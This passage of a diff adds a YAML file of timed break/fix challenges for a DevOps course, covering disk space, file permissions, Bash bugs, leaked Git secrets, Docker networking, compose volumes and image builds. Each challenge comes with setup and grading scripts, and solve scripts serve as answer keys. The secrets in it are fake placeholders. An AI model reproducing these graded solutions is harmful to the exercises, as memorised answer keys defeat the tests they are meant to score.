@@ -1,0 +1,1942 @@
+# Break/fix challenges: the course breaks something in a lab, you race the clock to fix it.
+#
+# Each one: id (stable: your best times are saved under it), module (the topic it belongs to),
+# title, level (1 easy, 2 medium, 3 hard), boss (true = the hard real task of that topic's Boss
+# level, one per topic), par (minutes: beat it for gold), lab (whose terminal you fix it in),
+# alert (the one-line page you get), story (Markdown), setup (bash that breaks things: it must
+# clean up an old attempt first, so Start again always works), check (bash, exit 0 = fixed),
+# hints, fix (Markdown shown after you solve it or give up: what was wrong and why it matters),
+# solve (bash that fixes it: only for testing the challenge, never sent to the page).
+#
+# Everything a challenge touches lives in ~/incidents/<id> of its lab, in Docker containers and
+# compose projects named inc-*, or in the "playground" namespace with the label incident=<id>.
+
+challenges:
+
+# ---------------- Linux ----------------
+- id: disk-hog
+  module: linux
+  title: The disk is almost full
+  level: 1
+  par: 8
+  lab: linux
+  alert: "DiskSpaceLow: /srv on web-1 is 97% full"
+  story: |
+    The web server's disk is nearly full. Everything is in `~/incidents/disk-hog/srv`.
+
+    Get `srv` **under 5 MB** without losing anything that matters:
+    - `srv/lib` is the app's data: don't touch it.
+    - `srv/www` is the website: keep it.
+    - The app is still writing to `srv/log/app/debug.log`, so that file must still exist.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/disk-hog"; rm -rf "$D"; mkdir -p "$D"/srv/log/app "$D"/srv/lib/app "$D"/srv/cache/thumbs "$D"/srv/www
+    cd "$D/srv"
+    head -c 30000000 /dev/zero > log/app/debug.log
+    for i in 1 2 3 4 5; do head -c 4000000 /dev/zero > "log/app/debug.log.$i"; done
+    for i in $(seq 1 300); do head -c 20000 /dev/urandom > "cache/thumbs/t$i.jpg"; done
+    printf 'id,name\n1,first\n2,second\n' > lib/app/data.csv
+    sha256sum lib/app/data.csv > ../.data.sha
+    echo '<h1>shop</h1>' > www/index.html
+  check: |
+    cd ~/incidents/disk-hog/srv || exit 1
+    [ -f log/app/debug.log ] && [ -f www/index.html ] && sha256sum -c --quiet ../.data.sha >/dev/null 2>&1 && [ "$(du -sk . | cut -f1)" -lt 5120 ]
+  hints:
+    - "du -sh ~/incidents/disk-hog/srv/* | sort -h   (which folder is big?)"
+    - "du -ah ~/incidents/disk-hog/srv | sort -h | tail   (the biggest single files)"
+    - "Empty a file without deleting it:  : > file   or   truncate -s 0 file"
+  fix: |
+    `du` finds where the space went: start wide (`du -sh *`), then go deeper. Here it was an old
+    debug log, its rotated copies and a thumbnail cache.
+
+    Why empty `debug.log` instead of deleting it? A running program keeps an open handle on the file.
+    If you `rm` it, the name is gone, but the space **isn't freed until the program closes it**.
+    That's the classic "I deleted 30 GB and df still says full". `lsof +L1` shows deleted files
+    that are still open. Long-term fix: logrotate, or log to stdout and let the platform keep them.
+  solve: |
+    cd ~/incidents/disk-hog/srv && : > log/app/debug.log && rm -f log/app/debug.log.* && rm -rf cache/thumbs/*
+
+- id: perm-maze
+  module: linux
+  boss: true
+  title: Deploy says done, app says no
+  level: 3
+  par: 15
+  lab: linux
+  alert: "Deploy of release v3 finished, but the app won't start"
+  story: |
+    The release lives in `~/incidents/perm-maze/app`. Running it should look like this:
+
+    ```
+    $ cd ~/incidents/perm-maze/app && ./current/run.sh
+    app up on port 5050 (release v3)
+    ```
+
+    It doesn't. Find every problem and fix it. The config holds a password, so **only you** may read
+    `app.env` (no group or other access at all). `chmod 777` is not a fix.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/perm-maze"; chmod -R u+rwx "$D" 2>/dev/null || true; rm -rf "$D"
+    mkdir -p "$D"/app/releases/v2 "$D"/app/releases/v3/config; cd "$D/app"
+    cat > releases/v3/run.sh <<'S'
+    #!/bin/bash
+    # Starts the app: reads its settings from config/app.env next to this script.
+    here="$(cd "$(dirname "$(readlink -f "$0")")" && pwd)"
+    . "$here/config/app.env"
+    echo "app up on port $PORT (release $RELEASE)"
+    S
+    printf 'PORT=5050\nRELEASE=v3\nDB_PASSWORD=hunter2\n' > releases/v3/config/app.env
+    chmod 644 releases/v3/run.sh releases/v3/config/app.env
+    ln -s releases/v2 current
+    chmod 000 releases/v3/config
+  check: |
+    cd ~/incidents/perm-maze/app || exit 1
+    out="$(./current/run.sh 2>&1)" && [ "$out" = "app up on port 5050 (release v3)" ] || exit 1
+    m=$(stat -c %a releases/v3/config/app.env) && [ "${m: -2}" = "00" ] || exit 1
+    [ -z "$(find releases -perm -o+w 2>/dev/null)" ]
+  hints:
+    - "ls -la current   (where does the symlink point?)"
+    - "ls -la releases/v3 releases/v3/config   (look at the permission letters)"
+    - "A folder needs x to go into it. A script needs x to run it. ln -sfn moves a symlink."
+  fix: |
+    Four layers, each a classic:
+    1. **The symlink** `current` still pointed at the old release v2. Many deploy tools (Capistrano,
+       Ansible's deploy_helper) work exactly like this: switching releases = moving one symlink,
+       so a rollback is also one `ln -sfn`.
+    2. **No execute bit** on `run.sh`: `chmod u+x` (or 755).
+    3. **The config folder was 000**. A folder needs `x` to be entered and `r` to be listed.
+    4. **The secret file** was 644 (anyone could read it). Secrets should be 600, owned by the app user.
+
+    `chmod -R 777` would have "worked" and left a password readable and writable by everyone on the box.
+  solve: |
+    cd ~/incidents/perm-maze/app && ln -sfn releases/v3 current && chmod 700 releases/v3/config && chmod 600 releases/v3/config/app.env && chmod 755 releases/v3/run.sh
+
+# ---------------- Bash ----------------
+- id: quote-bug
+  module: bash
+  title: The backup that said OK
+  level: 1
+  par: 10
+  lab: bash
+  alert: "Restore test failed: 2 of 3 files missing from last night's backup"
+  story: |
+    `~/incidents/quote-bug/backup.sh <source> <dest>` copies every file from one folder into another.
+    Last night it printed `backup OK`, but two files never made it. And when the source folder
+    didn't exist at all, it *still* said OK.
+
+    Fix the script so that:
+    - every file is copied, even with spaces in the names (try it: `./backup.sh data out`),
+    - it works when the folders themselves have spaces in their names,
+    - it **exits non-zero** with an error when the source folder doesn't exist.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/quote-bug"; rm -rf "$D"; mkdir -p "$D/data"; cd "$D"
+    printf 'buy milk\n' > "data/my notes.txt"
+    printf 'q1,q2\n1,2\n' > "data/report 2026.csv"
+    printf 'plain\n' > data/plain.txt
+    cat > backup.sh <<'S'
+    #!/bin/bash
+    # backup.sh <source folder> <backup folder>: copies every file in the source into the backup.
+    SRC=$1
+    DEST=$2
+    mkdir -p $DEST
+    for f in $(ls $SRC); do
+      cp $SRC/$f $DEST/ 2>/dev/null
+    done
+    echo "backup OK"
+    S
+    chmod +x backup.sh
+  check: |
+    cd ~/incidents/quote-bug || exit 1
+    rm -rf .t && mkdir .t && cp -r data ".t/my data" || exit 1
+    ./backup.sh ".t/my data" ".t/out dir" >/dev/null 2>&1 && diff -r ".t/my data" ".t/out dir" >/dev/null 2>&1 || { rm -rf .t; exit 1; }
+    ./backup.sh .t/nope .t/out2 >/dev/null 2>&1; rc=$?; rm -rf .t; [ $rc -ne 0 ]
+  hints:
+    - "Run it with bash -x ./backup.sh data out to watch each word it really runs."
+    - "Quote every variable: \"$SRC\". Loop over a glob, not ls:  for f in \"$SRC\"/*; do"
+    - "[ -d \"$SRC\" ] || { echo \"no folder $SRC\" >&2; exit 1; }"
+  fix: |
+    Unquoted variables get **split on spaces**: `cp $SRC/$f` with `my notes.txt` becomes two
+    arguments, `my` and `notes.txt`, and both fail. And `2>/dev/null` hid the errors.
+    `$(ls ...)` has the same problem, so loop over a glob (`"$SRC"/*`) instead.
+
+    A script that always prints "OK" is worse than no script: check your inputs, let errors
+    show, and exit non-zero on failure (`set -euo pipefail` helps). Cron and CI only know something
+    failed from the exit code. ShellCheck (`shellcheck backup.sh`) flags every one of these bugs.
+  solve: |
+    cat > ~/incidents/quote-bug/backup.sh <<'S'
+    #!/bin/bash
+    set -euo pipefail
+    SRC=$1 DEST=$2
+    [ -d "$SRC" ] || { echo "no such folder: $SRC" >&2; exit 1; }
+    mkdir -p "$DEST"
+    for f in "$SRC"/*; do cp "$f" "$DEST"/; done
+    echo "backup OK"
+    S
+
+- id: health-lies
+  module: bash
+  boss: true
+  title: The health check that never pages
+  level: 3
+  par: 15
+  lab: bash
+  alert: "Postmortem: db was down for 2 hours and nobody got paged"
+  story: |
+    Cron runs `~/incidents/health-lies/health.sh` every minute. It reads service names from
+    `services.txt`, looks at `status/<name>` (which says `up` when the service is fine) and is
+    supposed to **exit 1 when anything is down**, which pages someone.
+
+    Yesterday `status/db` said `not up` for two hours. The script printed nothing about db and exited 0.
+    There are **three** bugs. Fix the script (not `services.txt`: the tool that writes it never
+    ends the last line with a newline).
+
+    Needs: one `name: up` or `name: DOWN` line per service, and exit 1 if any are down.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/health-lies"; rm -rf "$D"; mkdir -p "$D/status"; cd "$D"
+    printf 'web\napi\ndb' > services.txt
+    for s in web api db; do echo up > "status/$s"; done
+    cat > health.sh <<'S'
+    #!/bin/bash
+    # health.sh: prints "<service>: up|DOWN" for each line in services.txt and exits 1 if any is down.
+    cd "$(dirname "$0")"
+    failed=0
+    cat services.txt | while read name; do
+      if grep -q up status/$name; then
+        echo "$name: up"
+      else
+        echo "$name: DOWN"
+        failed=1
+      fi
+    done
+    exit $failed
+    S
+    chmod +x health.sh
+  check: |
+    cd ~/incidents/health-lies || exit 1
+    reset() { printf 'web\napi\ndb' > services.txt; for s in web api db; do echo up > "status/$s"; done; }
+    reset
+    out=$(./health.sh 2>&1) || { reset; exit 1; }
+    [ "$(echo "$out" | grep -c ': up$')" = 3 ] || { reset; exit 1; }
+    echo "not up" > status/db; out=$(./health.sh 2>&1); rc=$?
+    [ $rc -ne 0 ] && echo "$out" | grep -qx 'db: DOWN' || { reset; exit 1; }
+    echo up > status/db; echo down > status/api; ./health.sh >/dev/null 2>&1; rc=$?
+    reset; [ $rc -ne 0 ]
+  hints:
+    - "Make db DOWN (echo 'not up' > status/db) and run it. Which line never shows up at all?"
+    - "Each side of a | runs in its own subshell. A variable set inside 'cat x | while' is gone after the loop."
+    - "while IFS= read -r name || [ -n \"$name\" ]; do ... done < services.txt   and compare the whole status: [ \"$(cat status/$name)\" = up ]"
+  fix: |
+    1. **The pipe**: `cat file | while ...` runs the loop in a subshell, so `failed=1` is lost
+       when the loop ends, and the script always exits 0. Use `while ...; done < services.txt`.
+    2. **The last line**: `read` returns false on a final line with no newline, so `db` was never
+       even checked. `|| [ -n "$name" ]` catches it.
+    3. **`grep -q up`** matches `not up`, `upgrading`, `backup`... Compare the whole value.
+
+    A monitor that can't fail is the most dangerous kind. Always test the failure path: break
+    it on purpose and make sure the alert really fires.
+  solve: |
+    cat > ~/incidents/health-lies/health.sh <<'S'
+    #!/bin/bash
+    cd "$(dirname "$0")"
+    failed=0
+    while IFS= read -r name || [ -n "$name" ]; do
+      if [ "$(cat "status/$name" 2>/dev/null)" = up ]; then echo "$name: up"; else echo "$name: DOWN"; failed=1; fi
+    done < services.txt
+    exit $failed
+    S
+
+# ---------------- Git ----------------
+- id: leaked-secret
+  module: git
+  title: A live key in the last commit
+  level: 2
+  par: 10
+  lab: git
+  alert: "You just committed STRIPE_KEY=sk_live_... (not pushed yet)"
+  story: |
+    In `~/incidents/leaked-secret/shop` your last commit, "Add health check", also added `.env`
+    with a live API key. Luckily it isn't pushed yet.
+
+    - Get the key **out of every commit** (no branch may still have it).
+    - Keep the health check change in `app.py`, committed.
+    - Keep your local `.env` file: the app needs it.
+    - Make sure `.env` can't be committed again (and commit that rule).
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/leaked-secret"; rm -rf "$D"; mkdir -p "$D/shop"; cd "$D/shop"
+    git init -q -b main; git config user.name "Dev"; git config user.email dev@example.com
+    printf 'def home():\n    return "shop"\n' > app.py; git add app.py; git commit -qm "First version"
+    printf 'def home():\n    return "shop"\n\ndef health():\n    return "ok"\n' > app.py
+    printf 'STRIPE_KEY=sk_live_51NotARealKey9f3k2\n' > .env
+    git add -A; git commit -qm "Add health check"
+  check: |
+    cd ~/incidents/leaked-secret/shop || exit 1
+    grep -q sk_live_51NotARealKey9f3k2 .env && git check-ignore -q .env && git ls-files --error-unmatch .gitignore >/dev/null 2>&1 || exit 1
+    ! git log --all -p | grep -q sk_live_51NotARealKey9f3k2 && git show HEAD:app.py | grep -q 'def health'
+  hints:
+    - "git show --stat HEAD   (what's in the last commit?)"
+    - "git rm --cached .env removes it from git but keeps the file on disk."
+    - "echo .env >> .gitignore, git add .gitignore, then git commit --amend to rewrite the unpushed commit."
+  fix: |
+    Because the commit was **not pushed**, rewriting it is safe: `git rm --cached .env`, add a
+    `.gitignore`, and `git commit --amend`. `--cached` is the key part: it untracks the file
+    without deleting your copy.
+
+    In real life, **rotate the key anyway**. Once a secret has been typed into a commit, treat it as
+    leaked. If it *had* been pushed, you'd need `git filter-repo` plus a force push, and GitHub
+    may already have scanned it. Prevent it next time with a `.gitignore` from day one and a
+    pre-commit hook like gitleaks.
+  solve: |
+    cd ~/incidents/leaked-secret/shop && git rm -q --cached .env && echo .env > .gitignore && git add .gitignore && git commit -q --amend -m "Add health check"
+
+- id: release-merge
+  module: git
+  boss: true
+  title: Release day merge
+  level: 3
+  par: 20
+  lab: git
+  alert: "Release blocked: feature/port won't merge, and main prints passwords"
+  story: |
+    `~/incidents/release-merge/app` is a clone of `origin.git` (next to it). `main` is **already
+    pushed and other people have pulled it**, so you must not rewrite its history.
+
+    1. Merge `feature/port` into `main`. In `config.yaml` keep **port 8080** (from the feature)
+       and **replicas 3** (from main).
+    2. Undo the "debug login" commit (it prints passwords), without removing it from history.
+    3. Push `main` to origin.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/release-merge"; rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    git init -q --bare -b main origin.git
+    git clone -q origin.git app 2>/dev/null; cd app
+    git config user.name Dev; git config user.email dev@example.com
+    printf 'name: shop\nport: 8000\nreplicas: 1\n' > config.yaml
+    printf 'def login(user, password):\n    return check(user, password)\n' > app.py
+    git add -A; git commit -qm "Initial app"; git push -q origin main 2>/dev/null
+    git switch -qc feature/port
+    sed -i 's/port: 8000/port: 8080/' config.yaml; git commit -qam "Serve on 8080"; git push -q -u origin feature/port 2>/dev/null
+    git switch -q main
+    sed -i 's/replicas: 1/replicas: 3/; s/port: 8000/port: 9000/' config.yaml; git commit -qam "Run 3 replicas on 9000"
+    printf 'def login(user, password):\n    print("DEBUG", user, password)\n    return check(user, password)\n' > app.py
+    git commit -qam "debug login"
+    git push -q origin main 2>/dev/null
+  check: |
+    cd ~/incidents/release-merge/origin.git || exit 1
+    git merge-base --is-ancestor feature/port main || exit 1
+    [ -n "$(git log main --format=%H --grep='^debug login$')" ] || exit 1
+    c=$(git show main:config.yaml) && echo "$c" | grep -qx 'port: 8080' && echo "$c" | grep -qx 'replicas: 3' && ! echo "$c" | grep -q '^[<>=|]\{7\}' || exit 1
+    ! git show main:app.py | grep -q 'print("DEBUG"' && git show main:app.py | grep -q 'return check'
+  hints:
+    - "git merge feature/port, then open config.yaml: keep the lines you want, delete the <<<<<<< ======= >>>>>>> markers, git add, git commit."
+    - "git log --oneline   then   git revert <hash of 'debug login'>   (a new commit that undoes it)."
+    - "git push origin main. If it says 'rejected', you rewrote history: don't force it, start again."
+  fix: |
+    Two rules for shared branches:
+    - **Merge conflicts** are git asking you to decide. Here both sides changed neighbouring lines, so
+      you had to write the right final file yourself.
+    - **`git revert`, never `reset`, on pushed history.** Revert adds a new commit that undoes the old
+      one, so everyone who pulled stays in sync. `reset` + force push rewrites history under
+      their feet. (The check made sure "debug login" is still in history: reverted, not erased.)
+
+    In a team you'd do the merge in a pull request with CI running, and protect `main` so force
+    pushes are blocked.
+  solve: |
+    cd ~/incidents/release-merge/app && { git merge -q feature/port -m "Merge feature/port" 2>/dev/null || true; } \
+      && printf 'name: shop\nport: 8080\nreplicas: 3\n' > config.yaml && git add config.yaml && git commit -qm "Merge feature/port" \
+      && git revert --no-edit "$(git log --format=%H --grep='^debug login$' -1)" >/dev/null && git push -q origin main 2>/dev/null
+
+# ---------------- Networking ----------------
+- id: no-dns
+  module: net
+  title: "bad address 'inc-api'"
+  level: 2
+  par: 10
+  lab: net
+  alert: "inc-app can't reach the api: wget: bad address 'inc-api'"
+  story: |
+    Two containers are running: `inc-api` (a tiny web server on port 8080 that answers `pong`) and
+    `inc-app`. From inside the app, this should print `pong`:
+
+    ```
+    $ docker exec inc-app wget -qO- http://inc-api:8080
+    ```
+
+    It says `bad address`. Fix it so the **name** works (not an IP address: IPs change every time a
+    container restarts), without deleting either container.
+  setup: |
+    docker rm -f inc-app inc-api >/dev/null 2>&1; docker network rm inc-net >/dev/null 2>&1
+    docker run -d --name inc-api busybox:1.37 sh -c 'mkdir -p /www && echo pong > /www/index.html && exec httpd -f -p 8080 -h /www' >/dev/null &&
+    docker run -d --name inc-app busybox:1.37 sleep 86400 >/dev/null
+  check: |
+    [ "$(docker exec inc-app wget -qO- -T 3 http://inc-api:8080 2>/dev/null)" = pong ] || exit 1
+    a=$(docker inspect -f '{{range $k, $v := .NetworkSettings.Networks}}{{$k}} {{end}}' inc-app) || exit 1
+    b=$(docker inspect -f '{{range $k, $v := .NetworkSettings.Networks}}{{$k}} {{end}}' inc-api) || exit 1
+    for n in $a; do [ "$n" != bridge ] && case " $b " in *" $n "*) exit 0 ;; esac; done; exit 1
+  hints:
+    - "docker inspect inc-app --format '{{json .NetworkSettings.Networks}}'   (which network are they on?)"
+    - "The default 'bridge' network has no DNS for container names. Your own networks do."
+    - "docker network create inc-net, then docker network connect inc-net <container> for both."
+  fix: |
+    Containers started without `--network` land on Docker's **default bridge**, which has no DNS
+    for container names. Any network *you* create gets Docker's built-in DNS server (127.0.0.11),
+    so containers find each other by name. That's why Compose always makes a network per project.
+
+    Kubernetes does the same job with CoreDNS: a Service named `api` is reachable as `api`,
+    `api.playground` or `api.playground.svc.cluster.local`.
+  solve: |
+    docker network create inc-net >/dev/null && docker network connect inc-net inc-app && docker network connect inc-net inc-api
+
+- id: three-layers
+  module: net
+  boss: true
+  title: Connection reset, layer by layer
+  level: 3
+  par: 15
+  lab: net
+  alert: "Synthetic check failed: curl localhost:8091 -> connection reset"
+  story: |
+    `~/incidents/three-layers/run.sh` (re)starts the edge web server `inc-edge`. It should serve the
+    files in `site/`, so from your terminal:
+
+    ```
+    $ curl localhost:8091          # prints pong
+    $ curl localhost:8091/health   # prints ok
+    ```
+
+    Neither works. Something is wrong at more than one layer. Fix `run.sh`, run it again, and
+    curl until both answer. Don't change the files in `site/`.
+  setup: |
+    set -e; : "${HOME:?}"
+    docker rm -f inc-edge >/dev/null 2>&1 || true
+    D="$HOME/incidents/three-layers"; rm -rf "$D"; mkdir -p "$D/site"; cd "$D"
+    echo pong > site/index.html; echo ok > site/health
+    cat > run.sh <<'S'
+    #!/bin/bash
+    # Recreates the edge web server. Run it again after you change anything here.
+    cd "$(dirname "$0")"
+    docker rm -f inc-edge >/dev/null 2>&1
+    docker run -d --name inc-edge -p 8091:80 -v "$PWD/www:/www:ro" busybox:1.37 httpd -f -p 127.0.0.1:8080 -h /www
+    S
+    chmod +x run.sh; ./run.sh >/dev/null
+  check: |
+    [ "$(curl -s -m 3 localhost:8091/)" = pong ] && [ "$(curl -s -m 3 localhost:8091/health)" = ok ]
+  hints:
+    - "docker port inc-edge, then docker exec inc-edge netstat -ltn   (what's published, and what's really listening?)"
+    - "127.0.0.1 inside a container means 'only from inside this container'. Docker's port forward comes from outside it."
+    - "docker exec inc-edge ls /www   (is the mount pointing at the right folder?)"
+  fix: |
+    Three layers, debugged from the outside in:
+    1. **Port mapping**: `-p 8091:80` forwarded to port 80, but the server listened on 8080. The
+       right side of `-p` is the port *inside* the container.
+    2. **Bind address**: `127.0.0.1:8080` only accepts connections from inside the container itself.
+       Published ports arrive on the container's network interface, so servers in containers
+       must listen on `0.0.0.0`. (Same bug in Kubernetes: the pod is "running" but the Service
+       gets connection refused.)
+    3. **The mount**: `$PWD/www` didn't exist, so Docker made an empty folder. The files were in `site/`.
+
+    `curl -v`, `docker port`, `netstat -ltn` / `ss -ltn` and `ls` inside the container check one layer each.
+  solve: |
+    cd ~/incidents/three-layers && sed -i 's|-p 8091:80 |-p 8091:8080 |; s|/www:/www:ro|/site:/www:ro|; s|-p 127.0.0.1:8080|-p 8080|' run.sh && ./run.sh >/dev/null && sleep 2
+
+# ---------------- Docker ----------------
+- id: crashloop
+  module: docker
+  title: Restarting (1) 3 seconds ago
+  level: 1
+  par: 8
+  lab: docker
+  alert: "inc-worker has restarted 40 times in 10 minutes"
+  story: |
+    The compose project in `~/incidents/crashloop` runs a worker called `inc-worker`. It keeps
+    restarting. Find out why (the logs will tell you) and fix the compose file so the worker
+    stays up and gets the right database URL from `worker.env`.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/crashloop"
+    [ -f "$D/compose.yaml" ] && (cd "$D" && docker compose down -t 0 >/dev/null 2>&1 || true)
+    docker rm -f inc-worker >/dev/null 2>&1 || true
+    rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    printf 'DB_URL=postgres://shop@db:5432/shop\n' > worker.env
+    cat > compose.yaml <<'Y'
+    name: inc-crash
+    services:
+      worker:
+        image: busybox:1.37
+        container_name: inc-worker
+        restart: always
+        command: ["sh", "-c", "if [ -z \"$$DB_URL\" ]; then echo 'FATAL: DB_URL is not set'; exit 1; fi; echo \"connected to $$DB_URL\"; exec sleep 86400"]
+        environment:
+          - DB_URL
+    Y
+    docker compose up -d >/dev/null 2>&1
+  check: |
+    [ "$(docker inspect -f '{{.State.Running}}' inc-worker 2>/dev/null)" = true ] && [ "$(docker exec inc-worker printenv DB_URL 2>/dev/null)" = "postgres://shop@db:5432/shop" ]
+  hints:
+    - "docker logs inc-worker   (what does it say right before it dies?)"
+    - "'- DB_URL' with no value copies DB_URL from YOUR shell, which doesn't have it."
+    - "env_file: worker.env  loads a file of KEY=value lines. Then docker compose up -d."
+  fix: |
+    `docker logs` first, always: the worker said `FATAL: DB_URL is not set`, and with
+    `restart: always` Docker just kept restarting it.
+
+    In Compose, `environment: [DB_URL]` (a name with no value) means "pass this variable through
+    from the shell that runs compose", and that shell didn't have it. `env_file: worker.env` loads
+    the file instead. In Kubernetes the same idea is `envFrom` with a ConfigMap or Secret, and a
+    crashing container shows up as `CrashLoopBackOff`.
+  solve: |
+    cd ~/incidents/crashloop && python3 - <<'P'
+    import re
+    s = open("compose.yaml").read()
+    s = s.replace("    environment:\n      - DB_URL\n", "    env_file: worker.env\n")
+    open("compose.yaml", "w").write(s)
+    P
+    docker compose up -d >/dev/null 2>&1 && sleep 2
+
+- id: notes-vanish
+  module: docker
+  boss: true
+  title: The notes vanish on every deploy
+  level: 3
+  par: 15
+  lab: docker
+  alert: "Users report: notes gone after this morning's deploy (again)"
+  story: |
+    `~/incidents/notes-vanish/compose.yaml` runs a small notes app (`inc-notes`). It keeps its
+    files in `/data` and serves them on port 8080 inside the container. You should reach it at
+    `curl localhost:8095`.
+
+    Three things are wrong. The check will:
+    1. write a note into `/data` in the running container,
+    2. `docker compose down` and `up -d --wait` (a normal redeploy, volumes kept),
+    3. read the note back through `localhost:8095`, and expect the container to be **healthy**.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/notes-vanish"
+    [ -f "$D/compose.yaml" ] && (cd "$D" && docker compose down -v -t 0 >/dev/null 2>&1 || true)
+    docker rm -f inc-notes >/dev/null 2>&1 || true; docker volume rm inc-notes_notes >/dev/null 2>&1 || true
+    rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    cat > compose.yaml <<'Y'
+    name: inc-notes
+    services:
+      notes:
+        image: busybox:1.37
+        container_name: inc-notes
+        command: ["sh", "-c", "mkdir -p /data; [ -f /data/index.html ] || echo 'notes app' > /data/index.html; exec httpd -f -p 8080 -h /data"]
+        ports:
+          - "8095:80"
+        volumes:
+          - notes:/srv/notes
+        healthcheck:
+          test: ["CMD", "curl", "-fs", "http://localhost:8080/"]
+          interval: 3s
+          timeout: 2s
+          retries: 3
+    volumes:
+      notes:
+    Y
+    docker compose up -d >/dev/null 2>&1
+  check: |
+    cd ~/incidents/notes-vanish || exit 1
+    v="saved-$(date +%s%N)"
+    docker exec inc-notes sh -c "echo $v > /data/check.txt" || exit 1
+    docker compose down -t 0 >/dev/null 2>&1 || exit 1
+    docker compose up -d --wait --wait-timeout 45 >/dev/null 2>&1 || exit 1
+    [ "$(curl -s -m 3 localhost:8095/check.txt)" = "$v" ] && [ "$(docker inspect -f '{{.State.Health.Status}}' inc-notes)" = healthy ]
+  hints:
+    - "docker ps (look at STATUS and PORTS), then docker inspect inc-notes --format '{{json .State.Health}}'"
+    - "Where does the app write (/data), and where is the volume mounted? The busybox image has wget, not curl."
+    - "ports are HOST:CONTAINER. After editing: docker compose up -d"
+  fix: |
+    1. **Volume in the wrong place**: the named volume was mounted at `/srv/notes`, but the app
+       writes to `/data`, which lived in the container's own layer and was thrown away on every
+       recreate. A volume only saves what's written *under its mount path*.
+    2. **Port mapping**: `8095:80`, but the app listens on 8080.
+    3. **Health check**: it called `curl`, which isn't in the busybox image, so the container was
+       never healthy (and anything with `depends_on: condition: service_healthy` would never
+       start). Health checks must use tools that exist in the image.
+
+    Never run `docker compose down -v` in production unless you mean it: `-v` deletes the volumes.
+  solve: |
+    cd ~/incidents/notes-vanish && sed -i 's|notes:/srv/notes|notes:/data|; s|"8095:80"|"8095:8080"|; s|\["CMD", "curl", "-fs", "http://localhost:8080/"\]|["CMD", "wget", "-q", "--spider", "http://localhost:8080/"]|' compose.yaml && docker compose up -d --wait >/dev/null 2>&1
+
+# ---------------- Building images ----------------
+- id: build-broken
+  module: containers
+  title: "COPY failed: not found"
+  level: 2
+  par: 10
+  lab: containers
+  alert: "CI: image build failing on main for 2 days"
+  story: |
+    In `~/incidents/build-broken`, `docker build -t inc-build .` fails. And the last time it
+    did build, the container wouldn't even start.
+
+    Make it build, and make `docker run --rm inc-build` print:
+
+    ```
+    hello from the app, version 1.4.2
+    ```
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/build-broken"; rm -rf "$D"; mkdir -p "$D/app"; cd "$D"
+    printf '#!/bin/sh\necho "hello from the app, version $(cat /srv/VERSION)"\n' > app/run.sh
+    echo 1.4.2 > app/VERSION
+    printf '# Keep the build context small: ignore everything, then allow what the image needs.\n*\n!README.md\n' > .dockerignore
+    echo '# shop worker' > README.md
+    cat > Dockerfile <<'D'
+    FROM alpine:3.22
+    WORKDIR /srv
+    COPY app/ ./
+    CMD ["sh run.sh"]
+    D
+  check: |
+    cd ~/incidents/build-broken && docker build -q -t inc-build:check . >/dev/null 2>&1 && [ "$(docker run --rm inc-build:check 2>/dev/null)" = "hello from the app, version 1.4.2" ]
+  hints:
+    - "Read the build error closely. Then cat .dockerignore: what does it let into the build?"
+    - "In .dockerignore, a line starting with ! adds a path back in."
+    - "Exec form: every argument is its own string: CMD [\"sh\", \"run.sh\"]"
+  fix: |
+    1. **`.dockerignore`** said "ignore everything except README.md", so `app/` was never sent to
+       the builder. Ignoring everything and adding back what you need is a good pattern; it just
+       has to add back the right things (`!app`).
+    2. **`CMD ["sh run.sh"]`** in exec form means "run a program literally named `sh run.sh`".
+       Each argument must be its own string: `["sh", "run.sh"]`.
+
+    When a build fails in CI, reproduce it locally with the same command first. Most of the time
+    it's the context (`.dockerignore`) or a path.
+  solve: |
+    cd ~/incidents/build-broken && printf '*\n!README.md\n!app\n' > .dockerignore && sed -i 's|CMD \["sh run.sh"\]|CMD ["sh", "run.sh"]|' Dockerfile
+
+- id: secret-layer
+  module: containers
+  boss: true
+  title: The token is still in the image
+  level: 3
+  par: 20
+  lab: containers
+  alert: "Security scan: GitHub token found in image layer 3 of inc-secret"
+  story: |
+    `~/incidents/secret-layer/Dockerfile` needs a token at build time to fetch private packages
+    (`fetch-deps.sh` pretends to). It deletes `token.txt` afterwards, but a scanner still found
+    the token in the image. It also runs as root.
+
+    Fix the Dockerfile so that:
+    - the build still uses the token, but **no layer** of the final image contains it,
+    - the container runs as a **non-root** user,
+    - `docker run --rm inc-secret` still prints the installed packages.
+
+    The check builds it with:
+    ```
+    $ docker build --secret id=token,src=token.txt -t inc-secret .
+    ```
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/secret-layer"; rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    echo "ghp_FakeTokenDoNotShip0000000000" > token.txt
+    printf 'left-pad==1.3.0\nis-even==1.0.0\n' > deps.txt
+    cat > fetch-deps.sh <<'S'
+    #!/bin/sh
+    # Pretend download of private packages: needs the token (file given as $1), writes /opt/deps/installed.txt
+    set -e
+    [ -s "$1" ] || { echo "no token at $1" >&2; exit 1; }
+    mkdir -p /opt/deps
+    sed 's/^/installed /' deps.txt > /opt/deps/installed.txt
+    S
+    cat > Dockerfile <<'D'
+    FROM alpine:3.22
+    WORKDIR /build
+    COPY token.txt deps.txt fetch-deps.sh ./
+    RUN sh fetch-deps.sh token.txt
+    RUN rm token.txt
+    CMD ["cat", "/opt/deps/installed.txt"]
+    D
+  check: |
+    cd ~/incidents/secret-layer || exit 1
+    docker build -q --secret id=token,src=token.txt -t inc-secret:check . >/dev/null 2>&1 || exit 1
+    [ "$(docker run --rm inc-secret:check 2>/dev/null)" = "$(printf 'installed left-pad==1.3.0\ninstalled is-even==1.0.0')" ] || exit 1
+    u=$(docker run --rm --entrypoint id inc-secret:check -u 2>/dev/null) && [ -n "$u" ] && [ "$u" != 0 ] || exit 1
+    rm -rf .scan && mkdir .scan && docker save inc-secret:check | tar -x -C .scan || { rm -rf .scan; exit 1; }
